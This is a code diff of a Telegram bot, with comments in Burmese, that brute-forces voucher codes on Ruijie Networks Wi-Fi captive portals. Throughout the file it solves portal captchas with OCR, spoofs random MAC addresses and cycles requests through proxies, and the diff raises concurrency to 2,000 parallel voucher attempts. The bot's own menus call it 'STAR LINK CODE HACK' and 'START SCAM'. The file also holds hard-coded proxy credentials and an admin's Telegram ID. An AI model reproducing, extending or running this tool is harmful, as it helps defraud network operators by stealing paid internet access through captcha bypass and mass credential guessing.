@@ -1,5 +1,4 @@
 import telebot, asyncio, aiohttp, json, base64, random, re, os, string, time, uuid
-import logging
 from telebot.async_telebot import AsyncTeleBot
 from telebot.types import InlineKeyboardMarkup, InlineKeyboardButton
 from aiohttp import web
@@ -8,746 +7,792 @@ import ddddocr
 import numpy as np
 from datetime import datetime, timedelta, timezone
 
-# ═══════════════════════════════════════════════════════════════════════════
-# Logging setup
-# ═══════════════════════════════════════════════════════════════════════════
-logging.basicConfig(
-    level=logging.INFO,
-    format='%(asctime)s [%(levelname)s] %(name)s: %(message)s',
-    datefmt='%Y-%m-%d %H:%M:%S',
-    handlers=[
-        logging.FileHandler('ruijie_bot.log'),
-        logging.StreamHandler()
-    ]
-)
-log = logging.getLogger("ruijie-bot")
+# ==================== CONFIGURATION ====================
+# Railway Variables tab တွင် ထည့်ရမည်
+BOT_TOKEN    = os.environ.get("BOT_TOKEN",    "")
+GITHUB_TOKEN = os.environ.get("GITHUB_TOKEN", "")
+REPO_OWNER   = os.environ.get("REPO_OWNER",   "")
+REPO_NAME    = os.environ.get("REPO_NAME",    "")
 
-# ── Environment variables ─────────────────────────────────────────────────
-BOT_TOKEN   = os.environ.get('BOT_TOKEN')
-GITHUB_TOKEN = os.environ.get('GITHUB_TOKEN')
-ADMIN_ID    = os.environ.get('ADMIN_ID')
-REPO_OWNER  = os.environ.get('REPO_OWNER')
-REPO_NAME   = os.environ.get('REPO_NAME')
-
-if not BOT_TOKEN:
-    raise SystemExit("❌ BOT_TOKEN environment variable not set")
-
-# ── Global structures ─────────────────────────────────────────────────────
-TG_MAX_LEN = 4000
-SUCCESS_CODE = asyncio.Queue()
-bot = AsyncTeleBot(BOT_TOKEN)
-
-user_data        = {}
-scan_tasks       = {}
-success_texts    = {}
-limited_texts    = {}
-captcha_state    = {}
-notify_setting   = {}
-DEFAULT_NOTIFY   = True
-last_scan_params = {}
-pending_brute    = {}
-success_messages = {}
-limited_messages = {}
-
-session    = None
-_connector = None
-
-CONCURRENCY              = 300
-BATCH_SIZE               = 500
-CAPTCHA_RETRY            = 8
-MAX_ATTEMPTS             = 3
-PROGRESS_INTERVAL        = 3
-GITHUB_INTERVAL          = 30
-SESSION_RECHECK_INTERVAL = 1800   # 30 minutes
-_voucher_sem = None
-_start_time  = time.monotonic()
-
-# ═══════════════════════════════════════════════════════════════════════════
-# Portal Configurations
-# ═══════════════════════════════════════════════════════════════════════════
-PORTAL_CONFIGS = {
-    "portal-mm-as": {
-        "domain": "portal-mm-as.ruijienetworks.com",
-        "base_url": "https://portal-mm-as.ruijienetworks.com",
-        "voucher_api": base64.b64decode(
-            b'aHR0cHM6Ly9wb3J0YWwtbW0tYXMucnVpamllbmV0d29ya3MuY29tL2FwaS9hdXRoL3ZvdWNoZXIvP2xhbmc9ZW5fVVM='
-        ).decode(),
-        "balance_api":        "https://portal-mm-as.ruijienetworks.com/api/auth/balance/getBalance",
-        "captcha_image_api":  "https://portal-mm-as.ruijienetworks.com/api/auth/captcha/image",
-        "captcha_verify_api": "https://portal-mm-as.ruijienetworks.com/api/auth/captcha/verify",
-        "referer_index":   "https://portal-mm-as.ruijienetworks.com/download/static/maccauth/src/index.html?RES=./../expand/res/mrlev58jlgslg49ervu&IS_EG=0&sessionId=",
-        "referer_balance": "https://portal-mm-as.ruijienetworks.com/download/static/maccauth/src/balance.html?RES=./../expand/res/4ukmferxbdgmt3m49po&sessionId={token}&lang=en_US&redirectUrl=https://www.ruijienetworks.com&authType=15",
-    },
-    "portal-as": {
-        "domain": "portal-as.ruijienetworks.com",
-        "base_url": "https://portal-as.ruijienetworks.com",
-        "voucher_api": base64.b64decode(
-            b'aHR0cHM6Ly9wb3J0YWwtYXMucnVpamllbmV0d29ya3MuY29tL2FwaS9hdXRoL3ZvdWNoZXIvP2xhbmc9ZW5fVVM='
-        ).decode(),
-        "balance_api":        "https://portal-as.ruijienetworks.com/api/auth/balance/getBalance",
-        "captcha_image_api":  "https://portal-as.ruijienetworks.com/api/auth/captcha/image",
-        "captcha_verify_api": "https://portal-as.ruijienetworks.com/api/auth/captcha/verify",
-        "referer_index":   "https://portal-as.ruijienetworks.com/download/static/maccauth/src/index.html?RES=./../expand/res/mrlev58jlgslg49ervu&IS_EG=0&sessionId=",
-        "referer_balance": "https://portal-as.ruijienetworks.com/download/static/maccauth/src/balance.html?RES=./../expand/res/4ukmferxbdgmt3m49po&sessionId={token}&lang=en_US&redirectUrl=https://www.ruijienetworks.com&authType=15",
-    },
-    "portal-eu": {
-        "domain": "portal-eu.ruijienetworks.com",
-        "base_url": "https://portal-eu.ruijienetworks.com",
-        "voucher_api": base64.b64decode(
-            b'aHR0cHM6Ly9wb3J0YWwtZXUucnVpamllbmV0d29ya3MuY29tL2FwaS9hdXRoL3ZvdWNoZXIvP2xhbmc9ZW5fVVM='
-        ).decode(),
-        "balance_api":        "https://portal-eu.ruijienetworks.com/api/auth/balance/getBalance",
-        "captcha_image_api":  "https://portal-eu.ruijienetworks.com/api/auth/captcha/image",
-        "captcha_verify_api": "https://portal-eu.ruijienetworks.com/api/auth/captcha/verify",
-        "referer_index":   "https://portal-eu.ruijienetworks.com/download/static/maccauth/src/index.html?RES=./../expand/res/mrlev58jlgslg49ervu&IS_EG=0&sessionId=",
-        "referer_balance": "https://portal-eu.ruijienetworks.com/download/static/maccauth/src/balance.html?RES=./../expand/res/4ukmferxbdgmt3m49po&sessionId={token}&lang=en_US&redirectUrl=https://www.ruijienetworks.com&authType=15",
-    },
-}
-
-DEFAULT_PORTAL = "portal-mm-as"
-
-# ── Trusted domains for signed WiFiDog URLs ───────────────────────────────
-TRUSTED_DOMAINS = [
-    'portal-mm-as.ruijienetworks.com',
-    'portal-as.ruijienetworks.com',
-    'portal-eu.ruijienetworks.com',
+# Admin Telegram IDs — ဤနေရာတွင် တိုက်ရိုက်ထည့်ပါ
+ADMINS = [
+    "1626617395",   # Admin 1 ID
+    "",   # Admin 2 ID
 ]
 
-def is_trusted_wifidog_url(url: str) -> bool:
-    """Return True if URL is from a known portal with a WiFiDog signature."""
-    return any(d in url for d in TRUSTED_DOMAINS) and 'sign=' in url
+# Startup validation
+_missing = [k for k, v in {
+    "BOT_TOKEN":    BOT_TOKEN,
+    "GITHUB_TOKEN": GITHUB_TOKEN,
+    "REPO_OWNER":   REPO_OWNER,
+    "REPO_NAME":    REPO_NAME,
+}.items() if not v]
+if _missing:
+    raise SystemExit(
+        f"❌ Railway Variables tab တွင် အောက်ပါများ မထည့်ရသေးပါ:\n"
+        + "\n".join(f"   • {k}" for k in _missing)
+    )
 
-def get_portal_config(session_url=None):
-    if session_url:
-        if "portal-mm-as" in session_url:
-            return PORTAL_CONFIGS["portal-mm-as"], "portal-mm-as"
-        elif "portal-eu" in session_url:
-            return PORTAL_CONFIGS["portal-eu"], "portal-eu"
-        elif "portal-as" in session_url:
-            return PORTAL_CONFIGS["portal-as"], "portal-as"
-    return PORTAL_CONFIGS[DEFAULT_PORTAL], DEFAULT_PORTAL
+def is_admin(user_id):
+    return str(user_id) in ADMINS
 
-# ── Message helpers ───────────────────────────────────────────────────────
-def _truncate(text, limit=TG_MAX_LEN):
-    if len(text) <= limit:
-        return text
-    return text[:limit - 20] + "\n… (truncated)"
+PROXY_LIST = [
+    "w9nx03l4kl8vdf0:iwx3ijrwgcyil91@rp.scrapegw.com:6060",
+]
 
-async def _safe_edit(chat_id, message_id, text, parse_mode=None):
-    text = _truncate(text)
-    try:
-        await bot.edit_message_text(
-            chat_id=chat_id,
-            message_id=message_id,
-            text=text,
-            parse_mode=parse_mode
-        )
-        return message_id
-    except Exception as e:
-        try:
-            sent = await bot.send_message(chat_id, text, parse_mode=parse_mode)
-            return sent.message_id
-        except Exception as e2:
-            log.warning(f"[_safe_edit] failed for {chat_id}: {e} / {e2}")
-            return message_id
+_proxy_index = 0
+def get_next_proxy():
+    global _proxy_index
+    if not PROXY_LIST:
+        return None
+    proxy = PROXY_LIST[_proxy_index % len(PROXY_LIST)]
+    _proxy_index += 1
+    return f"http://{proxy}"
 
-# ── Web server (keep-alive) ───────────────────────────────────────────────
+SUCCESS_CODE = asyncio.Queue()
+bot = AsyncTeleBot(BOT_TOKEN)
+user_data        = {}
+scan_tasks       = {}
+success_messages = {}
+success_texts    = {}
+limited_messages = {}
+limited_texts    = {}
+captcha_state    = {}
+session          = None
+_connector       = None
+_start_time      = time.monotonic()
+
+# ── Speed tuning ──────────────────────────────────────────
+VOUCHER_CONCURRENCY = 2000   # voucher POST တပြိုင်နက်
+CAPTCHA_POOL_SIZE   = 300    # pre-solved captcha အရေအတွက်
+CAPTCHA_SOLVERS     = 80     # captcha တပြိုင်နက် solve လုပ်သောလုပ်သား
+BATCH_SIZE          = 2000   # တကြိမ်စစ်သော code အရေအတွက်
+
+# ── Captcha pool (per scan) ───────────────────────────────
+_captcha_pool  = None   # asyncio.Queue — pre-solved (session_id, auth_code) pairs
+_filler_task   = None   # background task
+
+_voucher_sem   = None   # initialized in run_bruteforce
+_captcha_sem   = None   # initialized in run_bruteforce
+
+MAX_CONCURRENT_SCANS = 20
+active_scans_count   = 0
+active_scans_lock    = asyncio.Lock()
+
+# ───────────────────────────────────────────────────────────
+# Web server (keep-alive / Railway PORT)
+# ───────────────────────────────────────────────────────────
 async def handle(request):
-    return web.Response(text="Bot is awake and running 24/7! Updated: 2026-10-19")
+    return web.Response(text="Bot is awake and running 24/7!")
 
 async def web_server():
-    app = web.Application()
+    app    = web.Application()
     app.router.add_get('/', handle)
     runner = web.AppRunner(app)
     await runner.setup()
-    port = int(os.environ.get('BOT_PORT', 8099))
+    port = int(os.environ.get('PORT', os.environ.get('BOT_PORT', 8099)))
     site = web.TCPSite(runner, '0.0.0.0', port)
     await site.start()
 
-# ── GitHub helpers ────────────────────────────────────────────────────────
+# ───────────────────────────────────────────────────────────
+# GitHub helpers
+# ───────────────────────────────────────────────────────────
 async def get_file_content(path):
-    url = f"https://api.github.com/repos/{REPO_OWNER}/{REPO_NAME}/contents/{path}"
+    url     = f"https://api.github.com/repos/{REPO_OWNER}/{REPO_NAME}/contents/{path}"
     headers = {"Authorization": f"token {GITHUB_TOKEN}"}
-    try:
-        async with session.get(url, headers=headers) as response:
-            if response.status == 200:
-                data = await response.json()
-                content = base64.b64decode(data['content']).decode('utf-8')
-                return json.loads(content), data['sha']
-    except Exception as e:
-        log.error(f"[get_file_content] error: {e}")
+    async with session.get(url, headers=headers) as response:
+        if response.status == 200:
+            data    = await response.json()
+            content = base64.b64decode(data['content']).decode('utf-8')
+            return json.loads(content), data['sha']
     return {}, None
 
 async def update_file_content(path, content, sha, message):
-    url = f"https://api.github.com/repos/{REPO_OWNER}/{REPO_NAME}/contents/{path}"
-    headers = {
-        "Authorization": f"token {GITHUB_TOKEN}",
-        "Content-Type": "application/json"
-    }
+    url     = f"https://api.github.com/repos/{REPO_OWNER}/{REPO_NAME}/contents/{path}"
+    headers = {"Authorization": f"token {GITHUB_TOKEN}", "Content-Type": "application/json"}
     encoded = base64.b64encode(json.dumps(content).encode()).decode()
-    payload = {"message": message, "content": encoded}
-    if sha:
-        payload["sha"] = sha
+    payload = {"message": message, "content": encoded, "sha": sha}
     async with session.put(url, headers=headers, json=payload) as response:
         return await response.text()
 
-# ── Utility helpers ───────────────────────────────────────────────────────
-def plan_to_minutes(s):
-    if not s:
-        return 0
-    s = s.strip().lower()
-    if s in ('unlimit', 'unlimited'):
-        return float('inf')
-    total = 0
-    for val, unit in re.findall(r'(\d+)\s*(mo|min|h|d|m)\b', s):
-        val = int(val)
-        if unit == 'mo':   total += val * 30 * 24 * 60
-        elif unit == 'd':  total += val * 24 * 60
-        elif unit == 'h':  total += val * 60
-        elif unit in ('min', 'm'): total += val
-    return total
+# ───────────────────────────────────────────────────────────
+# Keyboards
+# ───────────────────────────────────────────────────────────
+def get_main_keyboard():
+    keyboard = InlineKeyboardMarkup(row_width=2)
+    keyboard.add(
+        InlineKeyboardButton("🔗 Portal URL ထည့်ရန်",         callback_data="menu_free_trial"),
+        InlineKeyboardButton("📋 Success Codes ကြည့်မည်",     callback_data="menu_result"),
+        InlineKeyboardButton("🔄 Recheck ပြန်လုပ်စစ်မည်",    callback_data="menu_recheck"),
+        InlineKeyboardButton("🛑 Scan ရပ်မည်",                callback_data="menu_stop"),
+    )
+    return keyboard
 
-def _parse_seconds(val):
-    secs  = int(val)
-    hours = secs // 3600
-    mins  = (secs % 3600) // 60
-    if hours > 0: return f"{hours}h {mins}m"
-    elif mins > 0: return f"{mins}m"
-    else: return f"{secs}s"
+def get_voucher_keyboard():
+    keyboard = InlineKeyboardMarkup(row_width=2)
+    keyboard.add(
+        InlineKeyboardButton("🔢 VOUCHER 6 လုံး",            callback_data="scan_6"),
+        InlineKeyboardButton("🔢 VOUCHER 7 လုံး",            callback_data="scan_7"),
+        InlineKeyboardButton("🔢 VOUCHER 8 လုံး",            callback_data="scan_8"),
+        InlineKeyboardButton("🔢 VOUCHER 9 လုံး",            callback_data="scan_9"),
+        InlineKeyboardButton("🔤 VOUCHER ascii-lower",        callback_data="scan_ascii-lower"),
+        InlineKeyboardButton("🔤 VOUCHER ascii-lower 9လုံး", callback_data="scan_ascii-lower9"),
+        InlineKeyboardButton("🎲 VOUCHER all",                callback_data="scan_all"),
+        InlineKeyboardButton("🔤+🔢 MIXED 6လုံး",            callback_data="scan_mixed"),
+        InlineKeyboardButton("🔤+🔢 MIXED 7လုံး",            callback_data="scan_mixed7"),
+        InlineKeyboardButton("🔤+🔢 MIXED 8လုံး",            callback_data="scan_mixed8"),
+        InlineKeyboardButton("🔤+🔢 MIXED 9လုံး",            callback_data="scan_mixed9"),
+        InlineKeyboardButton("🔙 Back",                       callback_data="menu_back"),
+    )
+    return keyboard
 
-def _parse_minutes(val):
-    total_mins = int(val)
-    if total_mins <= 0: return "0m"
-    if total_mins < 60: return f"{total_mins}m"
-    hours = total_mins // 60
-    mins  = total_mins % 60
-    if hours < 24:
-        return f"{hours}h {mins}m" if mins else f"{hours}h"
-    days = hours // 24
-    rem_hours = hours % 24
-    if days < 30:
-        return f"{days}d {rem_hours}h" if rem_hours else f"{days}d"
-    months   = days // 30
-    rem_days = days % 30
-    return f"{months}mo {rem_days}d" if rem_days else f"{months}mo"
+def get_digit_keyboard(mode):
+    keyboard = InlineKeyboardMarkup(row_width=5)
+    buttons  = [InlineKeyboardButton(str(i), callback_data=f"digit_{mode}_{i}") for i in range(10)]
+    keyboard.add(*buttons)
+    keyboard.add(InlineKeyboardButton("🎲 Random", callback_data=f"digit_{mode}_random"))
+    keyboard.add(InlineKeyboardButton("🔙 Back",   callback_data="menu_back"))
+    return keyboard
 
-def _format_bytes(bytes_val):
-    try:
-        bytes_val = float(bytes_val)
-        if bytes_val >= 1024**3: return f"{bytes_val/(1024**3):.3f} GB"
-        elif bytes_val >= 1024**2: return f"{bytes_val/(1024**2):.3f} MB"
-        elif bytes_val >= 1024:  return f"{bytes_val/1024:.3f} KB"
-        else: return f"{bytes_val:.0f} B"
-    except:
-        return "N/A"
+def get_start_scam_keyboard():
+    keyboard = InlineKeyboardMarkup(row_width=1)
+    keyboard.add(
+        InlineKeyboardButton("🚀 START SCAM", callback_data="menu_start_scam"),
+        InlineKeyboardButton("🔙 Back",        callback_data="menu_back"),
+    )
+    return keyboard
 
-def _format_quota(used, total=None):
-    try:
-        if isinstance(used, dict):
-            up   = used.get('up', used.get('upload', 0))
-            down = used.get('down', used.get('download', 0))
-            total_used = used.get('total', up + down)
-        else:
-            total_used, up, down = used, 0, 0
-        used_str = _format_bytes(total_used)
-        if up and down:
-            return f"{used_str}({_format_bytes(up)}↑ / {_format_bytes(down)}↓)"
-        return used_str
-    except:
-        return "N/A"
+def get_back_keyboard():
+    keyboard = InlineKeyboardMarkup(row_width=1)
+    keyboard.add(InlineKeyboardButton("🔙 Back", callback_data="menu_back"))
+    return keyboard
 
-def _parse_expire(expire_str):
-    if not expire_str or expire_str == "N/A":
-        return None
-    s = str(expire_str).strip()
-    formats = [
-        "%Y-%m-%d %H:%M:%S", "%Y-%m-%d %H:%M", "%Y-%m-%d",
-        "%Y/%m/%d %H:%M:%S", "%Y/%m/%d %H:%M", "%Y/%m/%d",
-        "%d-%m-%Y %H:%M:%S", "%d/%m/%Y %H:%M:%S",
-        "%Y-%m-%dT%H:%M:%S", "%Y-%m-%dT%H:%M:%SZ",
-    ]
-    for fmt in formats:
-        try:
-            return datetime.strptime(s, fmt)
-        except:
-            continue
-    return None
+def get_scam_button_keyboard():
+    keyboard = InlineKeyboardMarkup(row_width=1)
+    keyboard.add(
+        InlineKeyboardButton("🛑 STOP SCAM", callback_data="menu_stop"),
+        InlineKeyboardButton("🔙 Back",       callback_data="menu_back"),
+    )
+    return keyboard
 
-def is_expired(expire_str):
-    dt = _parse_expire(expire_str)
-    if dt is None:
-        return False
-    return dt < datetime.now()
+# ───────────────────────────────────────────────────────────
+# /start
+# ───────────────────────────────────────────────────────────
+@bot.message_handler(commands=['start'])
+async def start(message):
+    if message.chat.id not in user_data:
+        user_data[message.chat.id] = {}
 
-# ── Balance fetch ─────────────────────────────────────────────────────────
-async def get_balance(token, portal_config):
-    url = f"{portal_config['balance_api']}/{token}"
-    cookies = {
-        'sensorsdata2015jssdkcross': '%7B%22distinct_id%22%3A%2219e460ef444507-091ef90c028745-1e462c6e-343089-19e460ef4452ab%22%2C%22first_id%22%3A%22%22%2C%22props%22%3A%7B%22%24latest_traffic_source_type%22%3A%22%E7%9B%B4%E6%8E%A5%E6%B5%81%E9%87%8F%22%2C%22%24latest_search_keyword%22%3A%22%E6%9C%AA%E5%8F%96%E5%88%B0%E5%80%BC_%E7%9B%B4%E6%8E%A5%E6%89%93%E5%BC%80%22%2C%22%24latest_referrer%22%3A%22%22%7D%2C%22identities%22%3A%22eyIkaWRlbnRpdHlfY29va2llX2lkIjoiMTllNDYwZWY0NDQ1MDctMDkxZWY5MGMwMjg3NDUtMWU0NjJjNmUtMzQzMDg5LTE5ZTQ2MGVmNDQ1MmFiIn0%3D%22%2C%22history_login_id%22%3A%7B%22name%22%3A%22%22%2C%22value%22%3A%22%22%7D%2C%22%24device_id%22%3A%2219e460ef444507-091ef90c028745-1e462c6e-343089-19e460ef4452ab%22%7D',
-    }
-    headers = {
-        'authority':         portal_config['domain'],
-        'accept':            'application/json, text/javascript, */*; q=0.01',
-        'accept-language':   'en-US,en;q=0.9,my;q=0.8',
-        'content-type':      'application/json;',
-        'referer':           portal_config['referer_balance'].format(token=token),
-        'sec-ch-ua':         '"Chromium";v="139", "Not;A=Brand";v="99"',
-        'sec-ch-ua-mobile':  '?0',
-        'sec-ch-ua-platform':'"Linux"',
-        'sec-fetch-dest':    'empty',
-        'sec-fetch-mode':    'cors',
-        'sec-fetch-site':    'same-origin',
-        'user-agent':        'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Safari/537.36',
-        'x-requested-with':  'XMLHttpRequest',
-    }
-    try:
-        async with session.get(url, headers=headers, cookies=cookies,
-                               timeout=aiohttp.ClientTimeout(total=8)) as resp:
-            raw = await resp.text()
-            if resp.status != 200:
-                alt_url = f"{portal_config['base_url']}/api/macc2/balance/getBalance/{token}"
-                async with session.get(alt_url, headers=headers, cookies=cookies,
-                                       timeout=aiohttp.ClientTimeout(total=8)) as alt:
-                    raw = await alt.text()
-                    if alt.status != 200:
-                        return {"time":"N/A","usage":"N/A","quota":"N/A","plan":"N/A","expire":"N/A"}
-            try:
-                data = json.loads(raw)
-            except Exception:
-                return {"time":"N/A","usage":"N/A","quota":"N/A","plan":"N/A","expire":"N/A"}
+    user_name = message.from_user.first_name or message.from_user.username or "User"
+    user_id   = str(message.chat.id)
 
-            result     = {"time":"N/A","usage":"N/A","quota":"N/A","plan":"N/A","expire":"N/A"}
-            candidates = [data]
-            for nk in ['result', 'data']:
-                if isinstance(data, dict) and isinstance(data.get(nk), dict):
-                    candidates.append(data[nk])
+    welcome_text = f"""✨ STAR LINK CODE HACK ✨
 
-            for d in candidates:
-                if not isinstance(d, dict):
-                    continue
-                for key in ['totalMinutes','remainingMinutes','remainMinutes','leftMinutes','balance','remaining']:
-                    val = d.get(key)
-                    if val is not None:
-                        result["time"] = _parse_minutes(val)
-                        break
-                for key in ['remainingSeconds','remainTime','remainingTime','leftTime','timeLeft','remain_time']:
-                    val = d.get(key)
-                    if val is not None:
-                        result["time"] = _parse_seconds(val)
-                        break
-                usage = d.get('usage') or d.get('dataUsage') or d.get('traffic')
-                if usage:
-                    result["usage"] = _format_quota(usage) if isinstance(usage, dict) else _format_bytes(usage)
-                quota = d.get('quota') or d.get('dataQuota') or d.get('limit')
-                sq, tq = d.get('sessionQuota'), d.get('totalQuota')
-                if sq and tq:
-                    result["quota"] = f"{_format_bytes(sq)} / {_format_bytes(tq)}"
-                elif quota:
-                    result["quota"] = _format_bytes(quota)
-                plan = d.get('plan') or d.get('planName') or d.get('internetPlan') or d.get('package')
-                if plan:
-                    result["plan"] = str(plan)
-                expire = d.get('expireTime') or d.get('expiration') or d.get('expire') or d.get('validUntil')
-                if expire:
-                    result["expire"] = str(expire)
-            return result
-    except Exception as e:
-        log.error(f"[get_balance] error for {token}: {e}")
-        return {"time":"N/A","usage":"N/A","quota":"N/A","plan":"N/A","expire":"N/A"}
+👤 NAME: {user_name}
+🆔 USER ID: {user_id}
 
-# ── Code generators ───────────────────────────────────────────────────────
-def iter_codes(mode, length):
-    if mode == 1:   chars = string.digits
-    elif mode == 2: chars = string.ascii_lowercase
-    elif mode == 3: chars = string.ascii_uppercase
-    elif mode == 4: chars = string.ascii_letters
-    elif mode == 5: chars = string.ascii_lowercase + string.digits
-    else: raise ValueError(f"Invalid mode: {mode}. Use 1-5")
-    while True:
-        yield "".join(random.choice(chars) for _ in range(length))
+🎉 မင်္ဂလာပါ!
+အောက်ပါ Menu မှ သင်လိုချင်တာကိုရွေးချယ်ပါ။"""
 
-def format_progress(checked, total=None, speed=0, found=0, target=None):
-    lines = [
-        "📋 Status: Running",
-        f"⚡ Speed: {speed:,.0f}/min",
-        f"🔍 Checked: {checked:,}",
-        f"💎 Found: {found}",
-    ]
-    if target:
-        lines.append(f"🎯 Target: {found}/{target}")
-    return "\n".join(lines)
+    await bot.send_message(message.chat.id, welcome_text, reply_markup=get_main_keyboard())
 
-# ── CAPTCHA ───────────────────────────────────────────────────────────────
-_ocr = ddddocr.DdddOcr(show_ad=False)
+# ───────────────────────────────────────────────────────────
+# Callback handler
+# ───────────────────────────────────────────────────────────
+@bot.callback_query_handler(func=lambda call: True)
+async def callback_handler(call):
+    chat_id   = call.message.chat.id
+    user_id   = str(chat_id)
+    user_name = call.from_user.first_name or call.from_user.username or "User"
 
-def _ocr_sync(image_bytes):
-    nparr = np.frombuffer(image_bytes, np.uint8)
-    img   = cv2.imdecode(nparr, cv2.IMREAD_COLOR)
-    if img is None:
-        return None
-    gray = cv2.cvtColor(img, cv2.COLOR_BGR2GRAY)
-    _, thresh = cv2.threshold(gray, 0, 255, cv2.THRESH_BINARY + cv2.THRESH_OTSU)
-    _, buffer = cv2.imencode('.png', thresh)
-    result = _ocr.classification(buffer.tobytes())
-    return result.upper()
+    # ── Back ──────────────────────────────────────────────
+    if call.data == "menu_back":
+        text = f"""✨ STAR LINK CODE HACK ✨
 
-async def Captcha_Text(image_bytes):
-    return await asyncio.to_thread(_ocr_sync, image_bytes)
+👤 NAME: {user_name}
+🆔 USER ID: {user_id}
 
-def get_mac():
-    first_byte = random.choice([0x02, 0x06, 0x0A, 0x0E])
-    mac = [first_byte] + [random.randint(0x00, 0xff) for _ in range(5)]
-    return ':'.join(f'{x:02x}' for x in mac)
-
-def replace_mac(url, new_mac):
-    return re.sub(r'(?<=mac=)[^&]+', new_mac, url)
-
-# ═══════════════════════════════════════════════════════════════════════════
-# FIX: get_session_id — signed URL တွင် MAC မပြောင်းရ
-# ═══════════════════════════════════════════════════════════════════════════
-async def get_session_id(session_obj, session_url, previous_session_id=None):
-    """
-    WiFiDog portals ထံမှ sessionId ရယူသည်။
-    sign= ပါလျှင် MAC replace လုပ်မည်မဟုတ် (signature ပျက်မည်မို့)။
-    """
-    if 'sign=' in session_url:
-        # Signed URL → original MAC / signature ထားခဲ့
-        url = session_url
-    else:
-        mac = get_mac()
-        url = replace_mac(session_url, new_mac=mac)
-
-    headers = {
-        'accept':                    'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
-        'accept-language':           'en-US,en;q=0.9',
-        'priority':                  'u=0, i',
-        'referer':                   url,
-        'sec-ch-ua':                 '"Chromium";v="148", "Microsoft Edge";v="148", "Not/A)Brand";v="99"',
-        'sec-ch-ua-mobile':          '?0',
-        'sec-ch-ua-platform':        '"Android"',
-        'sec-fetch-dest':            'document',
-        'sec-fetch-mode':            'navigate',
-        'sec-fetch-site':            'same-origin',
-        'upgrade-insecure-requests': '1',
-        'user-agent':                'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36 Edg/148.0.0.0',
-        'cookie':                    'sensorsdata2015jssdkcross=%7B%22distinct_id%22%3A%2219e0ddbd9f2152-0df941f2efc6b08-4c657b58-1327104-19e0ddbd9f3a60%22%2C%22first_id%22%3A%22%22%2C%22props%22%3A%7B%22%24latest_traffic_source_type%22%3A%22%E8%87%AA%E7%84%B6%E6%90%9C%E7%B4%A2%E6%B5%81%E9%87%8F%22%2C%22%24latest_search_keyword%22%3A%22%E6%9C%AA%E5%8F%96%E5%88%B0%E5%80%BC%22%2C%22%24latest_referrer%22%3A%22https%3A%2F%2Fgemini.google.com%2F%22%7D%2C%22identities%22%3A%22eyIkaWRlbnRpdHlfY29va2llX2lkIjoiMTllMGRkYmQ5ZjIxNTItMGRmOTQxZjJlZmM2YjA4LTRjNjU3YjU4LTEzMjcxMDQtMTllMGRkYmQ5ZjNhNjAifQ%3D%3D%22%2C%22history_login_id%22%3A%7B%22name%22%3A%22%22%2C%22value%22%3A%22%22%7D%2C%22%24device_id%22%3A%2219e0ddbd9f2152-0df941f2efc6b08-4c657b58-1327104-19e0ddbd9f3a60%22%7D'
-    }
-    try:
-        async with session_obj.get(url, headers=headers, allow_redirects=True,
-                                   ssl=False) as req:
-            response_url = str(req.url)
-            # sessionId ကို redirect URL မှ ရှာ
-            sid = re.search(r"[?&]sessionId=([a-zA-Z0-9]+)", response_url)
-            if sid:
-                return sid.group(1)
-            # Response body မှ ရှာ (portal တချို့ body ထဲ embed)
-            try:
-                body = await req.text()
-                sid_b = re.search(r"[?&\"']sessionId[=:]([a-zA-Z0-9]+)", body)
-                if sid_b:
-                    return sid_b.group(1)
-            except:
-                pass
-            return previous_session_id
-    except Exception as e:
-        log.debug(f"[get_session_id] error: {e}")
-        return previous_session_id
-
-# ═══════════════════════════════════════════════════════════════════════════
-# FIX: check_session_url — trusted signed URL fallback
-# ═══════════════════════════════════════════════════════════════════════════
-async def check_session_url(session_url: str) -> bool:
-    """
-    Session URL တည်ရှိမှု စစ်ဆေးသည်။
-    3-layer check:
-      1) WiFiDog required params ရှိမရှိ
-      2) sessionId ရနိုင်မနိုင် (fixed: sign= URL = MAC မပြောင်း)
-      3) trusted domain + sign= → accept (portal network ပြဿနာဖြစ်နိုင်)
-    """
-    required_params = ['gw_id', 'gw_address', 'gw_port']
-    if not all(p in session_url for p in required_params):
-        log.warning("[check_session_url] missing required WiFiDog params")
-        return False
-
-    portal_config, portal_name = get_portal_config(session_url)
-
-    try:
-        async with aiohttp.ClientSession(
-            connector=_connector,
-            connector_owner=False,
-            cookie_jar=aiohttp.CookieJar(),
-            timeout=aiohttp.ClientTimeout(total=15)
-        ) as test_s:
-
-            # Layer 2: sessionId ရနိုင်မနိုင်
-            session_id = await get_session_id(test_s, session_url)
-            if session_id:
-                log.info(f"[check_session_url] ✓ sessionId={session_id[:20]}… portal={portal_name}")
-                return True
-
-            # Layer 2b: HTTP response check
-            try:
-                async with test_s.get(
-                    session_url,
-                    allow_redirects=True,
-                    ssl=False,
-                    timeout=aiohttp.ClientTimeout(total=10)
-                ) as resp:
-                    log.info(f"[check_session_url] HTTP status={resp.status} portal={portal_name}")
-                    if resp.status < 500:
-                        return True
-            except Exception as e2:
-                log.warning(f"[check_session_url] HTTP check failed: {e2}")
-
-    except Exception as e:
-        log.warning(f"[check_session_url] session error: {e}")
-
-    # Layer 3: trusted domain + sign= → trust (portal network ပြဿနာဖြစ်နိုင်)
-    if is_trusted_wifidog_url(session_url):
-        log.info(f"[check_session_url] ✓ trusted WiFiDog domain accepted (network fallback)")
-        return True
-
-    return False
-
-# ── CAPTCHA image / verify ────────────────────────────────────────────────
-async def Captcha_Image(session_obj, session_id, portal_config):
-    headers = {
-        'authority':         portal_config['domain'],
-        'accept':            'image/avif,image/webp,image/apng,image/svg+xml,image/*,*/*;q=0.8',
-        'accept-language':   'en-US,en;q=0.9,my;q=0.8',
-        'referer':           portal_config['referer_index'] + session_id,
-        'sec-ch-ua':         '"Chromium";v="139", "Not;A=Brand";v="99"',
-        'sec-ch-ua-mobile':  '?0',
-        'sec-ch-ua-platform':'"Linux"',
-        'sec-fetch-dest':    'image',
-        'sec-fetch-mode':    'no-cors',
-        'sec-fetch-site':    'same-origin',
-        'user-agent':        'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Safari/537.36',
-    }
-    params = {'sessionId': session_id, '_t': str(time.time())}
-    async with session_obj.get(portal_config['captcha_image_api'],
-                               params=params, headers=headers) as req:
-        return await req.read()
-
